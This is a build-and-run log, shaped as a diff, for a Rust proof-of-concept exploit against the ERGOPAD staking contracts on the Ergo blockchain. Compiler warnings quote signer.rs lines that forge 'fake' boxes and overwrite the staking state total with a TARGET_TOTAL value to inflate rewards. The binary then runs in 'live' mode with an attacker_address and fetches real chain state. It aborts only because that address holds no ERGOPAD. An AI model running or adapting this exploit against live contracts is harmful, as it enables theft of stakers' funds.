@@ -1,0 +1,203 @@
+   Compiling ergopad-poc v0.1.0 (/tmp/opencode/w3g62/ergo_poc_test/ergo_poc)
+warning: unnecessary parentheses around closure body
+   --> src/bin/signer.rs:173:117
+    |
+173 | ...c().iter().find(|t| t.token_id == ergopad_id).map(|t| (*t.amount.as_u64())).unwrap_or(0);
+    |                                                          ^                  ^
+    |
+    = note: `#[warn(unused_parens)]` (part of `#[warn(unused)]`) on by default
+help: remove these parentheses
+    |
+173 -     let pool_ergopad = pool_box.tokens.as_ref().unwrap().as_vec().iter().find(|t| t.token_id == ergopad_id).map(|t| (*t.amount.as_u64())).unwrap_or(0);
+173 +     let pool_ergopad = pool_box.tokens.as_ref().unwrap().as_vec().iter().find(|t| t.token_id == ergopad_id).map(|t| *t.amount.as_u64()).unwrap_or(0);
+    |
+
+warning: unnecessary parentheses around closure body
+   --> src/bin/signer.rs:174:125
+    |
+174 | ...c().iter().find(|t| t.token_id == ergopad_id).map(|t| (*t.amount.as_u64())).unwrap_or(0);
+    |                                                          ^                  ^
+    |
+help: remove these parentheses
+    |
+174 -     let emission_ergopad = emission_box.tokens.as_ref().unwrap().as_vec().iter().find(|t| t.token_id == ergopad_id).map(|t| (*t.amount.as_u64())).unwrap_or(0);
+174 +     let emission_ergopad = emission_box.tokens.as_ref().unwrap().as_vec().iter().find(|t| t.token_id == ergopad_id).map(|t| *t.amount.as_u64()).unwrap_or(0);
+    |
+
+warning: unnecessary parentheses around closure body
+   --> src/bin/signer.rs:198:139
+    |
+198 | ...c().iter().find(|t| t.token_id == ergopad_id).map(|t| (*t.amount.as_u64())).unwrap_or(0)));
+    |                                                          ^                  ^
+    |
+help: remove these parentheses
+    |
+198 -     ergopad_boxes.sort_by_key(|b| std::cmp::Reverse(b.tokens.as_ref().unwrap().as_vec().iter().find(|t| t.token_id == ergopad_id).map(|t| (*t.amount.as_u64())).unwrap_or(0)));
+198 +     ergopad_boxes.sort_by_key(|b| std::cmp::Reverse(b.tokens.as_ref().unwrap().as_vec().iter().find(|t| t.token_id == ergopad_id).map(|t| *t.amount.as_u64()).unwrap_or(0)));
+    |
+
+warning: unnecessary parentheses around method argument
+   --> src/bin/signer.rs:209:52
+    |
+209 |     let (extra_a, chg_a, fee_a) = funding.assemble((*box_a.value.as_u64()), MIN_BOX, FEE);
+    |                                                    ^                     ^
+    |
+help: remove these parentheses
+    |
+209 -     let (extra_a, chg_a, fee_a) = funding.assemble((*box_a.value.as_u64()), MIN_BOX, FEE);
+209 +     let (extra_a, chg_a, fee_a) = funding.assemble(*box_a.value.as_u64(), MIN_BOX, FEE);
+    |
+
+warning: unnecessary parentheses around assigned value
+   --> src/bin/signer.rs:237:17
+    |
+237 | ...   let a = (*t.amount.as_u64()); let left = if t.token_id == ergopad_id { a - STAKE_DEPOSIT } else { a }; if left > 0 { Some((t....
+    |               ^                  ^
+    |
+help: remove these parentheses
+    |
+237 -         let a = (*t.amount.as_u64()); let left = if t.token_id == ergopad_id { a - STAKE_DEPOSIT } else { a }; if left > 0 { Some((t.token_id, left)) } else { None }
+237 +         let a = *t.amount.as_u64(); let left = if t.token_id == ergopad_id { a - STAKE_DEPOSIT } else { a }; if left > 0 { Some((t.token_id, left)) } else { None }
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:241:28
+    |
+241 |     let state1 = candidate((*state_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(ve...
+    |                            ^                         ^
+    |
+help: remove these parentheses
+    |
+241 -     let state1 = candidate((*state_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(vec![Constant::from(vec![state_total_after_stake, checkpoint, stakers + 1, last_ts, cycle])]), h);
+241 +     let state1 = candidate(*state_box.value.as_u64(), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(vec![Constant::from(vec![state_total_after_stake, checkpoint, stakers + 1, last_ts, cycle])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:260:38
+    |
+260 |     let state_after_fake = candidate((*state1_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1...
+    |                                      ^                          ^
+    |
+help: remove these parentheses
+    |
+260 -     let state_after_fake = candidate((*state1_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(vec![Constant::from(vec![TARGET_TOTAL, checkpoint, stakers + 1, last_ts, cycle])]), h);
+260 +     let state_after_fake = candidate(*state1_box.value.as_u64(), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(vec![Constant::from(vec![TARGET_TOTAL, checkpoint, stakers + 1, last_ts, cycle])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:262:33
+    |
+262 |     let partial_out = candidate((*fake_box.value.as_u64()), &p2pk, &[(fake0, FAKE_AMOUNT), (fake1, fake_remaining)], regs(vec![Cons...
+    |                                 ^                        ^
+    |
+help: remove these parentheses
+    |
+262 -     let partial_out = candidate((*fake_box.value.as_u64()), &p2pk, &[(fake0, FAKE_AMOUNT), (fake1, fake_remaining)], regs(vec![Constant::from(vec![checkpoint, 0i64])]), h);
+262 +     let partial_out = candidate(*fake_box.value.as_u64(), &p2pk, &[(fake0, FAKE_AMOUNT), (fake1, fake_remaining)], regs(vec![Constant::from(vec![checkpoint, 0i64])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:275:38
+    |
+275 |     let state_after_emit = candidate((*state_after_fake_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_tok...
+    |                                      ^                                    ^
+    |
+help: remove these parentheses
+    |
+275 -     let state_after_emit = candidate((*state_after_fake_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(vec![Constant::from(vec![TARGET_TOTAL + pool_per_cycle - emission_ergopad as i64, checkpoint + 1, stakers + 1, last_ts + cycle, cycle])]), h);
+275 +     let state_after_emit = candidate(*state_after_fake_box.value.as_u64(), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal - 1)], regs(vec![Constant::from(vec![TARGET_TOTAL + pool_per_cycle - emission_ergopad as i64, checkpoint + 1, stakers + 1, last_ts + cycle, cycle])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:276:37
+    |
+276 |     let pool_after_emit = candidate((*pool_box.value.as_u64()), &pool_tree, &[(pool_nft, 1)], regs(vec![Constant::from(vec![pool_pe...
+    |                                     ^                        ^
+    |
+help: remove these parentheses
+    |
+276 -     let pool_after_emit = candidate((*pool_box.value.as_u64()), &pool_tree, &[(pool_nft, 1)], regs(vec![Constant::from(vec![pool_per_cycle])]), h);
+276 +     let pool_after_emit = candidate(*pool_box.value.as_u64(), &pool_tree, &[(pool_nft, 1)], regs(vec![Constant::from(vec![pool_per_cycle])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:277:41
+    |
+277 |     let emission_after_emit = candidate((*emission_box.value.as_u64()), &emission_tree, &[(emission_nft, 1), (ergopad_id, new_emiss...
+    |                                         ^                            ^
+    |
+help: remove these parentheses
+    |
+277 -     let emission_after_emit = candidate((*emission_box.value.as_u64()), &emission_tree, &[(emission_nft, 1), (ergopad_id, new_emission_amount as u64)], regs(vec![Constant::from(vec![TARGET_TOTAL, checkpoint, stakers + 1, new_emission_amount])]), h);
+277 +     let emission_after_emit = candidate(*emission_box.value.as_u64(), &emission_tree, &[(emission_nft, 1), (ergopad_id, new_emission_amount as u64)], regs(vec![Constant::from(vec![TARGET_TOTAL, checkpoint, stakers + 1, new_emission_amount])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:290:45
+    |
+290 |     let emission_after_compound = candidate((*emission_after_emit_box.value.as_u64()), &emission_tree, &[(emission_nft, 1)], regs(v...
+    |                                             ^                                       ^
+    |
+help: remove these parentheses
+    |
+290 -     let emission_after_compound = candidate((*emission_after_emit_box.value.as_u64()), &emission_tree, &[(emission_nft, 1)], regs(vec![Constant::from(vec![TARGET_TOTAL, checkpoint, stakers, new_emission_amount])]), h);
+290 +     let emission_after_compound = candidate(*emission_after_emit_box.value.as_u64(), &emission_tree, &[(emission_nft, 1)], regs(vec![Constant::from(vec![TARGET_TOTAL, checkpoint, stakers, new_emission_amount])]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:291:42
+    |
+291 |     let stake_after_compound = candidate((*stake_box.value.as_u64()), stake_tree, &[(stake_token, 1), (ergopad_id, stake_plus_rewar...
+    |                                          ^                         ^
+    |
+help: remove these parentheses
+    |
+291 -     let stake_after_compound = candidate((*stake_box.value.as_u64()), stake_tree, &[(stake_token, 1), (ergopad_id, stake_plus_reward)], regs(vec![Constant::from(vec![checkpoint + 1, stake_time]), Constant::from(state_id0.as_ref().to_vec())]), h);
+291 +     let stake_after_compound = candidate(*stake_box.value.as_u64(), stake_tree, &[(stake_token, 1), (ergopad_id, stake_plus_reward)], regs(vec![Constant::from(vec![checkpoint + 1, stake_time]), Constant::from(state_id0.as_ref().to_vec())]), h);
+    |
+
+warning: unnecessary parentheses around function argument
+   --> src/bin/signer.rs:303:41
+    |
+303 |     let state_after_unstake = candidate((*state_after_emit_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_...
+    |                                         ^                                    ^
+    |
+help: remove these parentheses
+    |
+303 -     let state_after_unstake = candidate((*state_after_emit_box.value.as_u64()), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal)], regs(vec![Constant::from(vec![unstake_total - stake_plus_reward as i64, checkpoint + 1, stakers, last_ts + cycle, cycle])]), h);
+303 +     let state_after_unstake = candidate(*state_after_emit_box.value.as_u64(), &state_tree, &[(state_nft, 1), (stake_token, stake_token_bal)], regs(vec![Constant::from(vec![unstake_total - stake_plus_reward as i64, checkpoint + 1, stakers, last_ts + cycle, cycle])]), h);
+    |
+
+warning: function `box_val` is never used
+  --> src/bin/signer.rs:50:4
+   |
+50 | fn box_val(b: &ErgoBox) -> u64 { *b.value.as_u64() }
+   |    ^^^^^^^
+   |
+   = note: `#[warn(dead_code)]` (part of `#[warn(unused)]`) on by default
+
+warning: function `tok_amt` is never used
+  --> src/bin/signer.rs:51:4
+   |
+51 | fn tok_amt(t: &Token) -> u64 { *t.amount.as_u64() }
+   |    ^^^^^^^
+
+warning: call to `.clone()` on a reference in this situation does nothing
+  --> src/bin/signer.rs:66:133
+   |
+66 | ...TokenId::from(Digest32::try_from(id.as_ref().clone()).unwrap()) }
+   |                                                ^^^^^^^^ help: remove this redundant call
+   |
+   = note: the type `[u8]` does not implement `Clone`, so calling `clone` on `&[u8]` copies the reference, which does not do anything and can be removed
+   = note: `#[warn(noop_method_call)]` on by default
+
+warning: `ergopad-poc` (bin "signer") generated 17 warnings (run `cargo fix --bin "signer" -p ergopad-poc` to apply 15 suggestions)
+    Finished `dev` profile [unoptimized + debuginfo] target(s) in 2.33s
+     Running `target/debug/signer live`
+attacker_address=9eatpGQdYNjTi5ZZLK7Bo7C3ms6oECPnxbQTRn6sDcBNLMYSCa8
+live fetch: node_height=1949284 attacker_boxes=0 balance_items_total=0
+[live] LIVE STATE: total=24514691332 checkpoint=1095 stakers=1774 pool_ergopad=18084994 emission_ergopad=1076 new_emission=18086070 unstaked=24514691332 stake_plus_reward=18087070 immediate_out=13565303 (25% penalty=4521767)
+
+thread 'main' (1098772) panicked at src/bin/signer.rs:199:74:
+ABORT: attacker P2PK address 9eatpGQdYNjTi5ZZLK7Bo7C3ms6oECPnxbQTRn6sDcBNLMYSCa8 needs one box holding >=1001 base units ERGOPAD (10.01 ERGOPAD) to stake 1000 and keep >=1 for the key check; none found
+note: run with `RUST_BACKTRACE=1` environment variable to display a backtrace
